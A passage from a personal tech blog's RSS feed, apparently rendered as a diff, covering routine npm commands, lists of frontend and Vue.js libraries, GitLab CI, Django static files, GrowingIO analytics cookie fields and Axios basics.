+&lt;pre tabindex="0" class="chroma"&gt;&lt;code class="language-bash" data-lang="bash"&gt;&lt;span class="line"&gt;&lt;span class="cl"&gt;npm install &lt;span class="o"&gt;[&lt;/span&gt;package name&lt;span class="o"&gt;]&lt;/span&gt;@&lt;span class="s2"&gt;&amp;#34;&amp;gt;=2.0.0 &amp;lt;1.0.0&amp;#34;&lt;/span&gt; --save
+&lt;/span&gt;&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/td&gt;&lt;/tr&gt;&lt;/table&gt;
+&lt;/div&gt;
+&lt;/div&gt;&lt;ul&gt;
+&lt;li&gt;Remove a global package&lt;/li&gt;
+&lt;/ul&gt;
+&lt;div class="highlight"&gt;&lt;div class="chroma"&gt;
+&lt;table class="lntable"&gt;&lt;tr&gt;&lt;td class="lntd"&gt;
+&lt;pre tabindex="0" class="chroma"&gt;&lt;code&gt;&lt;span class="lnt"&gt;1
+&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/td&gt;
+&lt;td class="lntd"&gt;
+&lt;pre tabindex="0" class="chroma"&gt;&lt;code class="language-bash" data-lang="bash"&gt;&lt;span class="line"&gt;&lt;span class="cl"&gt;npm uninstall &lt;span class="o"&gt;[&lt;/span&gt;package name&lt;span class="o"&gt;]&lt;/span&gt; -g
+&lt;/span&gt;&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/td&gt;&lt;/tr&gt;&lt;/table&gt;
+&lt;/div&gt;
+&lt;/div&gt;&lt;ul&gt;
+&lt;li&gt;Remove a local package&lt;/li&gt;
+&lt;/ul&gt;
+&lt;div class="highlight"&gt;&lt;div class="chroma"&gt;
+&lt;table class="lntable"&gt;&lt;tr&gt;&lt;td class="lntd"&gt;
+&lt;pre tabindex="0" class="chroma"&gt;&lt;code&gt;&lt;span class="lnt"&gt;1
+&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/td&gt;
+&lt;td class="lntd"&gt;
+&lt;pre tabindex="0" class="chroma"&gt;&lt;code class="language-bash" data-lang="bash"&gt;&lt;span class="line"&gt;&lt;span class="cl"&gt;npm uninstall &lt;span class="o"&gt;[&lt;/span&gt;package name&lt;span class="o"&gt;]&lt;/span&gt;
+&lt;/span&gt;&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/td&gt;&lt;/tr&gt;&lt;/table&gt;
+&lt;/div&gt;
+&lt;/div&gt;&lt;ul&gt;
+&lt;li&gt;List all locally updatable packages&lt;/li&gt;
+&lt;/ul&gt;
+&lt;div class="highlight"&gt;&lt;div class="chroma"&gt;
+&lt;table class="lntable"&gt;&lt;tr&gt;&lt;td class="lntd"&gt;
+&lt;pre tabindex="0" class="chroma"&gt;&lt;code&gt;&lt;span class="lnt"&gt;1
+&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/td&gt;
+&lt;td class="lntd"&gt;
+&lt;pre tabindex="0" class="chroma"&gt;&lt;code class="language-bash" data-lang="bash"&gt;&lt;span class="line"&gt;&lt;span class="cl"&gt;npm outdated
+&lt;/span&gt;&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/td&gt;&lt;/tr&gt;&lt;/table&gt;
+&lt;/div&gt;
+&lt;/div&gt;&lt;ul&gt;
+&lt;li&gt;Upgrade all packages&lt;/li&gt;
+&lt;/ul&gt;
+&lt;div class="highlight"&gt;&lt;div class="chroma"&gt;
+&lt;table class="lntable"&gt;&lt;tr&gt;&lt;td class="lntd"&gt;
+&lt;pre tabindex="0" class="chroma"&gt;&lt;code&gt;&lt;span class="lnt"&gt;1
+&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/td&gt;
+&lt;td class="lntd"&gt;
+&lt;pre tabindex="0" class="chroma"&gt;&lt;code class="language-bash" data-lang="bash"&gt;&lt;span class="line"&gt;&lt;span class="cl"&gt;npm update
+&lt;/span&gt;&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/td&gt;&lt;/tr&gt;&lt;/table&gt;
+&lt;/div&gt;
+&lt;/div&gt;</description><dc:creator>WeChat Official Account</dc:creator><category>Commands</category><category>Frontend</category><category>NPM</category><category>Node.js</category><category>R&amp;D</category><category>Learning</category></item><item><title>Common Frontend Component List</title><link>https://www.chenshaowen.com/en/blog/component-list-of-front-library.html</link><pubDate>Fri, 19 Jan 2018 00:00:00 +0000</pubDate><atom:modified>Fri, 19 Jan 2018 00:00:00 +0000</atom:modified><guid>https://www.chenshaowen.com/en/blog/component-list-of-front-library.html</guid><description>&lt;p&gt;&lt;strong&gt;&lt;a href="https://github.com/CodeSeven/toastr"&gt;toastr&lt;/a&gt;&lt;/strong&gt;&lt;/p&gt;
+&lt;p&gt;Toast notification popups&lt;/p&gt;
+&lt;p&gt;&lt;strong&gt;&lt;a href="https://github.com/aui/artDialog"&gt;artDialog&lt;/a&gt;&lt;/strong&gt;&lt;/p&gt;
+&lt;p&gt;Dialog component&lt;/p&gt;
+&lt;p&gt;&lt;strong&gt;&lt;a href="https://datatables.net/"&gt;DataTables&lt;/a&gt;&lt;/strong&gt;&lt;/p&gt;
+&lt;p&gt;A jQuery-based table plugin&lt;/p&gt;
+&lt;p&gt;&lt;strong&gt;&lt;a href="https://www.telerik.com/kendo-ui"&gt;KendoUI&lt;/a&gt;&lt;/strong&gt;&lt;/p&gt;
+&lt;p&gt;A very complete UI framework, with many components&lt;/p&gt;
+&lt;p&gt;&lt;strong&gt;&lt;a href="http://www.wangeditor.com/"&gt;wangEditor&lt;/a&gt;&lt;/strong&gt;&lt;/p&gt;
+&lt;p&gt;Web rich text editor&lt;/p&gt;
+&lt;p&gt;&lt;strong&gt;&lt;a href="https://www.jstree.com/"&gt;jstree&lt;/a&gt;&lt;/strong&gt;&lt;/p&gt;
+&lt;p&gt;Web tree structure component&lt;/p&gt;
+&lt;p&gt;&lt;strong&gt;&lt;a href="http://www.hcharts.cn"&gt;highcharts&lt;/a&gt;&lt;/strong&gt;&lt;/p&gt;
+&lt;p&gt;&lt;strong&gt;&lt;a href="http://echarts.baidu.com/"&gt;echarts&lt;/a&gt;&lt;/strong&gt;&lt;/p&gt;
+&lt;p&gt;&lt;strong&gt;&lt;a href="https://d3js.org/"&gt;D3js&lt;/a&gt;&lt;/strong&gt;&lt;/p&gt;
+&lt;p&gt;Data charts&lt;/p&gt;
+&lt;p&gt;&lt;strong&gt;&lt;a href="https://select2.github.io/"&gt;select2&lt;/a&gt;&lt;/strong&gt;&lt;/p&gt;
+&lt;p&gt;Dropdown select&lt;/p&gt;
+&lt;p&gt;&lt;strong&gt;&lt;a href="http://jqueryvalidation.org/"&gt;validate&lt;/a&gt;&lt;/strong&gt;&lt;/p&gt;
+&lt;p&gt;jQuery-based form validation&lt;/p&gt;
+&lt;p&gt;&lt;strong&gt;&lt;a href="https://vuejs.org/"&gt;Vuejs&lt;/a&gt;&lt;/strong&gt;&lt;/p&gt;
+&lt;p&gt;Can be used for two-way data binding, and also for building single-page applications&lt;/p&gt;</description><dc:creator>WeChat Official Account</dc:creator><category>Frontend</category><category>JavaScript</category><category>Components</category><category>R&amp;D</category><category>Learning</category><category>Libraries</category></item><item><title>Frontend Webpack Practice of GitLab CI</title><link>https://www.chenshaowen.com/en/blog/front-webpack-practice-of-gitlab-ci.html</link><pubDate>Wed, 08 Nov 2017 09:15:56 +0000</pubDate><atom:modified>Wed, 08 Nov 2017 09:15:56 +0000</atom:modified><guid>https://www.chenshaowen.com/en/blog/front-webpack-practice-of-gitlab-ci.html</guid><description>&lt;blockquote&gt;
+&lt;p&gt;Starting with GitLab 8.0, GitLab began integrating CI (Continuous Integration) functionality. You only need to add a Runner on the server and a .gitlab-ci.yml file in the project, and you can run CI. In &lt;a href="https://www.chenshaowen.com/en/blog/build-and-configure-of-gitlab.html"&gt;GitLab Setup and Configuration&lt;/a&gt; I recorded the whole process of setting up a GitLab service from scratch. In &lt;a href="https://www.chenshaowen.com/en/blog/ci-practice-of-using-gitlab.html"&gt;GitLab CI Continuous Integration&lt;/a&gt; I explained some basic concepts of GitLab CI and gave a simple Demo.&lt;br /&gt;
+This article mainly discusses the multi-person development workflow when using Git as the code repository; in the frontend development process, how to use the GitLab-CI tool to automatically compile Webpack projects.&lt;/p&gt;</description><dc:creator>WeChat Official Account</dc:creator><category>Frontend</category><category>Continuous Integration</category><category>Tools</category><category>DevOps</category><category>GitLab</category><category>CICD</category></item><item><title>Controlling Static File Versions in Django</title><link>https://www.chenshaowen.com/en/blog/control-of-static-file-version-in-django.html</link><pubDate>Fri, 06 Oct 2017 09:58:43 +0000</pubDate><atom:modified>Fri, 06 Oct 2017 09:58:43 +0000</atom:modified><guid>https://www.chenshaowen.com/en/blog/control-of-static-file-version-in-django.html</guid><description>&lt;blockquote&gt;
+&lt;p&gt;To respond quickly to user needs and meet the requirements of marketing campaigns, internet products usually have a very high release frequency. Adopting agile development shortens the delivery cycle and speeds up product iteration, but it also brings challenges to a project&amp;rsquo;s file management. Frontend engineering faces users directly, bears the brunt, and deserves the most attention. With frequently updated images, styles, and interactions, and different versions of files, how do you ensure users get a predictable result? This article starts from exactly this question and discusses the relevant solutions.&lt;/p&gt;</description><dc:creator>WeChat Official Account</dc:creator><category>Django</category><category>Frontend</category><category>JavaScript</category><category>Files</category><category>R&amp;D</category><category>Version</category></item><item><title>Django Static File Handling</title><link>https://www.chenshaowen.com/en/blog/django-static-file-processing.html</link><pubDate>Thu, 05 Oct 2017 15:42:27 +0000</pubDate><atom:modified>Thu, 05 Oct 2017 15:42:27 +0000</atom:modified><guid>https://www.chenshaowen.com/en/blog/django-static-file-processing.html</guid><description>&lt;h2 id="1-categories-of-django-static-files"&gt;1. Categories of Django Static Files&lt;/h2&gt;
+&lt;p&gt;Django static files fall into two categories: static and media.&lt;/p&gt;
+&lt;ul&gt;
+&lt;li&gt;static: files referenced by pages, such as JS, CSS, and images&lt;/li&gt;
+&lt;li&gt;media: files uploaded by users&lt;/li&gt;
+&lt;/ul&gt;
+&lt;h2 id="2-production-environment-configuration"&gt;2. Production Environment Configuration&lt;/h2&gt;
+&lt;p&gt;In production, you usually configure Nginx to forward static file requests while Django handles dynamic requests.&lt;/p&gt;</description><dc:creator>WeChat Official Account</dc:creator><category>Django</category><category>Frontend</category><category>Files</category><category>Python</category><category>R&amp;D</category></item><item><title>GrowingIO Data Collection Field Analysis</title><link>https://www.chenshaowen.com/en/blog/growingio-collect-js-field-analysis.html</link><pubDate>Tue, 08 Aug 2017 22:01:35 +0000</pubDate><atom:modified>Tue, 08 Aug 2017 22:01:35 +0000</atom:modified><guid>https://www.chenshaowen.com/en/blog/growingio-collect-js-field-analysis.html</guid><description>&lt;h2 id="1-field-meanings"&gt;1. Field Meanings&lt;/h2&gt;
+&lt;h3 id="11-u-user-id"&gt;1.1 u, User ID&lt;/h3&gt;
+&lt;div class="highlight"&gt;&lt;div class="chroma"&gt;
+&lt;table class="lntable"&gt;&lt;tr&gt;&lt;td class="lntd"&gt;
+&lt;pre tabindex="0" class="chroma"&gt;&lt;code&gt;&lt;span class="lnt"&gt;1
+&lt;/span&gt;&lt;span class="lnt"&gt;2
+&lt;/span&gt;&lt;span class="lnt"&gt;3
+&lt;/span&gt;&lt;span class="lnt"&gt;4
+&lt;/span&gt;&lt;span class="lnt"&gt;5
+&lt;/span&gt;&lt;span class="lnt"&gt;6
+&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/td&gt;
+&lt;td class="lntd"&gt;
+&lt;pre tabindex="0" class="chroma"&gt;&lt;code class="language-javascript" data-lang="javascript"&gt;&lt;span class="line"&gt;&lt;span class="cl"&gt;&lt;span class="k"&gt;if&lt;/span&gt; &lt;span class="nx"&gt;cookie&lt;/span&gt;&lt;span class="p"&gt;.&lt;/span&gt;&lt;span class="nx"&gt;has&lt;/span&gt;&lt;span class="p"&gt;(&lt;/span&gt;&lt;span class="nx"&gt;gr_user_id&lt;/span&gt;&lt;span class="p"&gt;){&lt;/span&gt;
+&lt;/span&gt;&lt;/span&gt;&lt;span class="line"&gt;&lt;span class="cl"&gt; &lt;span class="c1"&gt;//使用 cookie 中的 gr_user_id 有效期十年
+&lt;/span&gt;&lt;/span&gt;&lt;/span&gt;&lt;span class="line"&gt;&lt;span class="cl"&gt;&lt;span class="c1"&gt;&lt;/span&gt;&lt;span class="p"&gt;}&lt;/span&gt;
+&lt;/span&gt;&lt;/span&gt;&lt;span class="line"&gt;&lt;span class="cl"&gt;&lt;span class="k"&gt;else&lt;/span&gt; &lt;span class="p"&gt;{&lt;/span&gt;
+&lt;/span&gt;&lt;/span&gt;&lt;span class="line"&gt;&lt;span class="cl"&gt; &lt;span class="c1"&gt;//按照 &amp;#34;xxxxxxxx-xxxx-xxxx-xxxx-xxxxxxxxxxxx&amp;#34; 格式，随机生成一个 gr_user_id
+&lt;/span&gt;&lt;/span&gt;&lt;/span&gt;&lt;span class="line"&gt;&lt;span class="cl"&gt;&lt;span class="c1"&gt;&lt;/span&gt;&lt;span class="p"&gt;}&lt;/span&gt;
+&lt;/span&gt;&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/td&gt;&lt;/tr&gt;&lt;/table&gt;
+&lt;/div&gt;
+&lt;/div&gt;&lt;h3 id="12-s-session-id"&gt;1.2 s, Session ID&lt;/h3&gt;
+&lt;div class="highlight"&gt;&lt;div class="chroma"&gt;
+&lt;table class="lntable"&gt;&lt;tr&gt;&lt;td class="lntd"&gt;
+&lt;pre tabindex="0" class="chroma"&gt;&lt;code&gt;&lt;span class="lnt"&gt;1
+&lt;/span&gt;&lt;span class="lnt"&gt;2
+&lt;/span&gt;&lt;span class="lnt"&gt;3
+&lt;/span&gt;&lt;span class="lnt"&gt;4
+&lt;/span&gt;&lt;span class="lnt"&gt;5
+&lt;/span&gt;&lt;span class="lnt"&gt;6
+&lt;/span&gt;&lt;span class="lnt"&gt;7
+&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/td&gt;
+&lt;td class="lntd"&gt;
+&lt;pre tabindex="0" class="chroma"&gt;&lt;code class="language-javascript" data-lang="javascript"&gt;&lt;span class="line"&gt;&lt;span class="cl"&gt;&lt;span class="k"&gt;if&lt;/span&gt; &lt;span class="nx"&gt;cookie&lt;/span&gt;&lt;span class="p"&gt;.&lt;/span&gt;&lt;span class="nx"&gt;has&lt;/span&gt;&lt;span class="p"&gt;(&lt;/span&gt;&lt;span class="nx"&gt;gr_session_id_&lt;/span&gt;&lt;span class="p"&gt;){&lt;/span&gt;
+&lt;/span&gt;&lt;/span&gt;&lt;span class="line"&gt;&lt;span class="cl"&gt; &lt;span class="c1"&gt;//使用 cookie 中的 gr_session_id_
+&lt;/span&gt;&lt;/span&gt;&lt;/span&gt;&lt;span class="line"&gt;&lt;span class="cl"&gt;&lt;span class="c1"&gt;&lt;/span&gt; &lt;span class="c1"&gt;//gr_session_id_，的有效期为 100 分钟
+&lt;/span&gt;&lt;/span&gt;&lt;/span&gt;&lt;span class="line"&gt;&lt;span class="cl"&gt;&lt;span class="c1"&gt;&lt;/span&gt;&lt;span class="p"&gt;}&lt;/span&gt;
+&lt;/span&gt;&lt;/span&gt;&lt;span class="line"&gt;&lt;span class="cl"&gt;&lt;span class="k"&gt;else&lt;/span&gt; &lt;span class="p"&gt;{&lt;/span&gt;
+&lt;/span&gt;&lt;/span&gt;&lt;span class="line"&gt;&lt;span class="cl"&gt; &lt;span class="c1"&gt;//按照 &amp;#34;xxxxxxxx-xxxx-xxxx-xxxx-xxxxxxxxxxxx&amp;#34; 格式，随机生成一个 gr_session_id_
+&lt;/span&gt;&lt;/span&gt;&lt;/span&gt;&lt;span class="line"&gt;&lt;span class="cl"&gt;&lt;span class="c1"&gt;&lt;/span&gt;&lt;span class="p"&gt;}&lt;/span&gt;
+&lt;/span&gt;&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/td&gt;&lt;/tr&gt;&lt;/table&gt;
+&lt;/div&gt;
+&lt;/div&gt;&lt;h3 id="13-t-event-type"&gt;1.3 t, Event Type&lt;/h3&gt;
+&lt;ul&gt;
+&lt;li&gt;imp, display&lt;/li&gt;
+&lt;li&gt;vst, visit&lt;/li&gt;
+&lt;li&gt;clck, click&lt;/li&gt;
+&lt;li&gt;chng, change&lt;/li&gt;
+&lt;li&gt;sbmt, submit&lt;/li&gt;
+&lt;/ul&gt;
+&lt;h3 id="14-tm-current-time"&gt;1.4 tm, Current Time&lt;/h3&gt;
+&lt;div class="highlight"&gt;&lt;div class="chroma"&gt;
+&lt;table class="lntable"&gt;&lt;tr&gt;&lt;td class="lntd"&gt;
+&lt;pre tabindex="0" class="chroma"&gt;&lt;code&gt;&lt;span class="lnt"&gt;1
+&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/td&gt;
+&lt;td class="lntd"&gt;
+&lt;pre tabindex="0" class="chroma"&gt;&lt;code class="language-javascript" data-lang="javascript"&gt;&lt;span class="line"&gt;&lt;span class="cl"&gt;&lt;span class="o"&gt;+&lt;/span&gt;&lt;span class="nb"&gt;Date&lt;/span&gt;&lt;span class="p"&gt;.&lt;/span&gt;&lt;span class="nx"&gt;now&lt;/span&gt;&lt;span class="p"&gt;();&lt;/span&gt;
+&lt;/span&gt;&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/td&gt;&lt;/tr&gt;&lt;/table&gt;
+&lt;/div&gt;
+&lt;/div&gt;&lt;p&gt;The browser&amp;rsquo;s current time when the data is sent.&lt;/p&gt;</description><dc:creator>WeChat Official Account</dc:creator><category>Data</category><category>Frontend</category><category>Analysis</category><category>Tracking</category><category>Operations</category><category>R&amp;D</category><category>Learning</category><category>Data Collection</category></item><item><title>Axios ajax</title><link>https://www.chenshaowen.com/en/blog/axios-ajax.html</link><pubDate>Fri, 04 Aug 2017 07:07:11 +0000</pubDate><atom:modified>Fri, 04 Aug 2017 07:07:11 +0000</atom:modified><guid>https://www.chenshaowen.com/en/blog/axios-ajax.html</guid><description>&lt;h2 id="1-basic-concepts"&gt;1. Basic Concepts&lt;/h2&gt;
+&lt;h3 id="11-ajax"&gt;1.1 Ajax&lt;/h3&gt;
+&lt;p&gt;Ajax stands for &amp;ldquo;Asynchronous JavaScript and XML&amp;rdquo;. At its core it is made up of the JavaScript, XmlHttpRequest, and DOM objects: through the XmlHttpRequest object it sends an asynchronous request to the server, gets data back from the server, and then uses JavaScript to manipulate the DOM and update the page.&lt;/p&gt;</description><dc:creator>WeChat Official Account</dc:creator><category>Frontend</category><category>Tools</category><category>Axios</category><category>Ajax</category><category>API</category></item><item><title>Vue.js Component Library</title><link>https://www.chenshaowen.com/en/blog/vuejs-component-library.html</link><pubDate>Thu, 03 Aug 2017 21:53:02 +0000</pubDate><atom:modified>Thu, 03 Aug 2017 21:53:02 +0000</atom:modified><guid>https://www.chenshaowen.com/en/blog/vuejs-component-library.html</guid><description>&lt;h2 id="1-ui-components"&gt;1. UI Components&lt;/h2&gt;
+&lt;ul&gt;
+&lt;li&gt;&lt;a href="https://github.com/ElemeFE/element"&gt;element&lt;/a&gt; - A Vue 2 web UI toolkit from Ele.me&lt;/li&gt;
+&lt;li&gt;&lt;a href="https://github.com/airyland/vux"&gt;Vux&lt;/a&gt; - A component library based on Vue and WeUI&lt;/li&gt;
+&lt;li&gt;&lt;a href="https://github.com/iview/iview"&gt;iview&lt;/a&gt; - An open-source UI component library based on Vuejs&lt;/li&gt;
+&lt;li&gt;&lt;a href="https://github.com/ElemeFE/mint-ui"&gt;mint-ui&lt;/a&gt; - Mobile UI elements for Vue 2&lt;/li&gt;
+&lt;li&gt;&lt;a href="https://github.com/museui/muse-ui"&gt;muse-ui&lt;/a&gt; - A responsive UI library with consistent styling across all three platforms&lt;/li&gt;
+&lt;li&gt;&lt;a href="https://github.com/marcosmoura/vue-material"&gt;vue-material&lt;/a&gt; - Build beautiful apps with Vue Material and Vue 2&lt;/li&gt;
+&lt;li&gt;&lt;a href="https://github.com/vuetifyjs/vuetify"&gt;vuetify&lt;/a&gt; - A Vue JS 2 component framework built for mobile&lt;/li&gt;
+&lt;li&gt;&lt;a href="https://github.com/JosephusPaye/Keen-UI"&gt;Keen-UI&lt;/a&gt; - A lightweight collection of basic UI components&lt;/li&gt;
+&lt;li&gt;&lt;a href="https://github.com/wangdahoo/vonic"&gt;vonic&lt;/a&gt; - Quickly build mobile single-page applications&lt;/li&gt;
+&lt;li&gt;&lt;a href="https://github.com/monterail/vue-multiselect"&gt;vue-multiselect&lt;/a&gt; - A Vue.js select box solution&lt;/li&gt;
+&lt;li&gt;&lt;a href="https://github.com/egoist/eme"&gt;eme&lt;/a&gt; - An elegant Markdown editor&lt;/li&gt;
+&lt;li&gt;&lt;a href="https://github.com/taylorchen709/vueAdmin"&gt;vueAdmin&lt;/a&gt; - A simple admin template based on vuejs2 and element&lt;/li&gt;
+&lt;li&gt;&lt;a href="https://github.com/pi0/bootstrap-vue"&gt;bootstrap-vue&lt;/a&gt; - Twitter&amp;rsquo;s Bootstrap 4 components for Vuejs2&lt;/li&gt;
+&lt;li&gt;&lt;a href="https://github.com/David-Desmaisons/Vue.Draggable"&gt;Vue.Draggable&lt;/a&gt; - Drag-and-drop with view-model array synchronization&lt;/li&gt;
+&lt;li&gt;&lt;a href="https://github.com/Zulko/eagle.js"&gt;eagle.js&lt;/a&gt; - A slide presentation framework for hackers&lt;/li&gt;
+&lt;li&gt;&lt;a href="https://github.com/surmon-china/vue-awesome-swiper"&gt;vue-awesome-swiper&lt;/a&gt; - A touch slider component for vue.js&lt;/li&gt;
+&lt;li&gt;&lt;a href="https://github.com/ratiw/vue-table"&gt;vue-table&lt;/a&gt; - Simplifies data tables&lt;/li&gt;
+&lt;li&gt;&lt;a href="https://github.com/Coffcer/vue-chat"&gt;vue-chat&lt;/a&gt; - A chat example using vuejs, vuex, and webpack&lt;/li&gt;
+&lt;li&gt;&lt;a href="https://github.com/chenz24/vue-blu"&gt;vue-blu&lt;/a&gt; - Helps you build web apps with ease&lt;/li&gt;
+&lt;li&gt;&lt;a href="https://github.com/hilongjw/vue-recyclerview"&gt;vue-recyclerview&lt;/a&gt; - vue-recyclerview for managing large lists&lt;/li&gt;
+&lt;li&gt;&lt;a href="https://github.com/OYsun/VueCircleMenu"&gt;VueCircleMenu&lt;/a&gt; - A beautiful circular menu for Vue&lt;/li&gt;
+&lt;li&gt;&lt;a href="https://github.com/ElemeFE/vue-infinite-scroll"&gt;vue-infinite-scroll&lt;/a&gt; - An infinite scroll directive for VueJS&lt;/li&gt;
+&lt;li&gt;&lt;a href="https://github.com/rafaelpimpa/buefy"&gt;buefy&lt;/a&gt; - A lightweight library of responsive UI components&lt;/li&gt;
+&lt;li&gt;&lt;a href="https://github.com/FE-Driver/vue-beauty"&gt;vue-beauty&lt;/a&gt; - Beautiful UI components built with vue and ant design&lt;/li&gt;
+&lt;li&gt;&lt;a href="https://github.com/MopTym/vue-waterfall"&gt;vue-waterfall&lt;/a&gt; - A waterfall layout component for Vue.js&lt;/li&gt;
+&lt;li&gt;&lt;a href="https://github.com/luojilab/radon-ui"&gt;radon-ui&lt;/a&gt; - A Vue component library for rapid product development&lt;/li&gt;
+&lt;li&gt;&lt;a href="https://github.com/lookstudios/vue-loop"&gt;vue-loop&lt;/a&gt; - Infinite content looping&lt;/li&gt;
+&lt;li&gt;&lt;a href="https://github.com/apertureless/vue-chartjs"&gt;vue-chartjs&lt;/a&gt; - A Chartjs wrapper for Vue&lt;/li&gt;
+&lt;li&gt;&lt;a href="https://github.com/myronliu347/vue-carbon"&gt;vue-carbon&lt;/a&gt; - A Material Design-style mobile experience built with Vue&lt;/li&gt;
+&lt;li&gt;&lt;a href="https://github.com/vuejs/vue-syntax-highlight"&gt;vue-syntax-highlight&lt;/a&gt; - Sublime Text syntax highlighting&lt;/li&gt;
+&lt;li&gt;&lt;a href="https://github.com/Justineo/vue-echarts"&gt;vue-echarts&lt;/a&gt; - An ECharts component for VueJS&lt;/li&gt;
+&lt;li&gt;&lt;a href="https://github.com/surmon-china/vue-quill-editor"&gt;vue-quill-editor&lt;/a&gt; - A rich text editor based on Quill for Vue 2&lt;/li&gt;
+&lt;li&gt;&lt;a href="https://github.com/ElemeFE/vue-amap"&gt;vue-amap&lt;/a&gt; - A map component based on Vue 2 and AMap&lt;/li&gt;
+&lt;li&gt;&lt;a href="https://github.com/jinzhe/vue-calendar"&gt;vue-calendar&lt;/a&gt; - A date picker plugin&lt;/li&gt;
+&lt;li&gt;&lt;a href="https://github.com/PeachScript/vue-infinite-loading"&gt;vue-infinite-loading&lt;/a&gt; - An infinite scroll plugin for VueJS&lt;/li&gt;
+&lt;/ul&gt;
+&lt;h2 id="2-development-frameworks"&gt;2. Development Frameworks&lt;/h2&gt;
+&lt;ul&gt;
+&lt;li&gt;&lt;a href="https://github.com/vuejs/vue"&gt;vue.js&lt;/a&gt; - A popular, lightweight, and efficient approach to frontend componentization&lt;/li&gt;
+&lt;li&gt;&lt;a href="https://github.com/fundon/vue-admin"&gt;vue-admin&lt;/a&gt; - A Vue admin panel framework&lt;/li&gt;
+&lt;li&gt;&lt;a href="https://github.com/quasarframework/quasar"&gt;quasar&lt;/a&gt; - Responsive websites and hybrid mobile apps&lt;/li&gt;
+&lt;li&gt;&lt;a href="https://github.com/SimulatedGREG/electron-vue"&gt;electron-vue&lt;/a&gt; - A quick-start boilerplate for Electron and VueJS&lt;/li&gt;
+&lt;li&gt;&lt;a href="https://github.com/PanJiaChen/vue-element-admin"&gt;vue-element-admin&lt;/a&gt; - A vue2 admin system template&lt;/li&gt;
+&lt;li&gt;&lt;a href="https://github.com/egoist/vuepack"&gt;vuepack&lt;/a&gt; - A modern VueJS starter&lt;/li&gt;
+&lt;li&gt;&lt;a href="https://github.com/N3-components/N3-components"&gt;N3-components&lt;/a&gt; - Quickly build pages and apps&lt;/li&gt;
+&lt;li&gt;&lt;a href="https://github.com/honraytech/VueThink"&gt;VueThink&lt;/a&gt; - A front-end/back-end separation framework&lt;/li&gt;
+&lt;li&gt;&lt;a href="https://github.com/petervmeijgaard/vue-2.0-boilerplate"&gt;vue-2.0-boilerplate&lt;/a&gt; - A Vue 2 single-page application boilerplate&lt;/li&gt;
+&lt;li&gt;&lt;a href="https://github.com/hanan198501/vue-spa-template"&gt;vue-spa-template&lt;/a&gt; - Single-page application development after front-end/back-end separation&lt;/li&gt;
+&lt;/ul&gt;
+&lt;h2 id="3-utility-libraries"&gt;3. Utility Libraries&lt;/h2&gt;
+&lt;ul&gt;
+&lt;li&gt;&lt;a href="https://github.com/vuejs/vuex"&gt;vuex&lt;/a&gt; - A state management pattern designed specifically for Vue.js application development&lt;/li&gt;
+&lt;li&gt;&lt;a href="https://github.com/vuejs/vue-loader"&gt;vue-loader&lt;/a&gt; - A Vue.js component loading plugin for Webpack&lt;/li&gt;
+&lt;li&gt;&lt;a href="https://github.com/vuejs/vue-validator"&gt;vue-validator&lt;/a&gt; - A validator plugin for Vue&lt;/li&gt;
+&lt;li&gt;&lt;a href="https://github.com/hilongjw/vue-lazyload"&gt;vue-lazyload&lt;/a&gt; - A Vue module for lazy loading&lt;/li&gt;
+&lt;li&gt;&lt;a href="https://github.com/monterail/vuelidate"&gt;vuelidate&lt;/a&gt; - Simple, lightweight, model-based validation for Vue.js&lt;/li&gt;
+&lt;li&gt;&lt;a href="https://github.com/kazupon/vue-i18n"&gt;vue-i18n&lt;/a&gt; - An internationalization plugin for VueJS&lt;/li&gt;
+&lt;li&gt;&lt;a href="https://github.com/zerqu/qingcheng"&gt;qingcheng&lt;/a&gt; - The qingcheng theme&lt;/li&gt;
+&lt;li&gt;&lt;a href="https://github.com/MetinSeylan/Vue-Socket.io"&gt;Vue-Socketio&lt;/a&gt; - A socketio implementation for VueJS&lt;/li&gt;
+&lt;li&gt;&lt;a href="https://github.com/Justineo/vue-awesome"&gt;vue-awesome&lt;/a&gt; - A Font Awesome component for VueJS&lt;/li&gt;
+&lt;li&gt;&lt;a href="https://github.com/ElemeFE/vue-desktop"&gt;vue-desktop&lt;/a&gt; - A UI library for building admin panel websites&lt;/li&gt;
+&lt;li&gt;&lt;a href="https://github.com/imcvampire/vue-axios"&gt;vue-axios&lt;/a&gt; - A wrapper that integrates axios into VueJS&lt;/li&gt;
+&lt;li&gt;&lt;a href="https://github.com/declandewet/vue-meta"&gt;vue-meta&lt;/a&gt; - Manages an app&amp;rsquo;s meta information&lt;/li&gt;
+&lt;li&gt;&lt;a href="https://github.com/ktquez/vue-head"&gt;vue-head&lt;/a&gt; - Manipulates the meta information of head tags&lt;/li&gt;
+&lt;li&gt;&lt;a href="https://github.com/Akryum/meteor-vue-component"&gt;meteor-vue-component&lt;/a&gt; - Integrates Vue and Meteor&lt;/li&gt;
+&lt;li&gt;&lt;a href="https://github.com/eddyerburgh/avoriaz"&gt;avoriaz&lt;/a&gt; - A VueJS testing utility library&lt;/li&gt;
+&lt;li&gt;&lt;a href="https://github.com/LinusBorg/portal-vue"&gt;portal-vue&lt;/a&gt; - Renders DOM outside a component&lt;/li&gt;
+&lt;li&gt;&lt;a href="https://github.com/jrainlau/vue-flatpickr"&gt;vue-flatpickr&lt;/a&gt; - A Vue component wrapping Flatpickr&lt;/li&gt;
+&lt;/ul&gt;
+&lt;h2 id="4-server-side"&gt;4. Server-Side&lt;/h2&gt;
+&lt;ul&gt;
+&lt;li&gt;&lt;a href="https://github.com/nuxt/nuxt.js"&gt;nuxt.js&lt;/a&gt; - A minimal framework for server-side rendering of Vue apps&lt;/li&gt;
+&lt;li&gt;&lt;a href="https://github.com/egoist/unvue"&gt;unvue&lt;/a&gt; - Simple universal VueJS applications&lt;/li&gt;
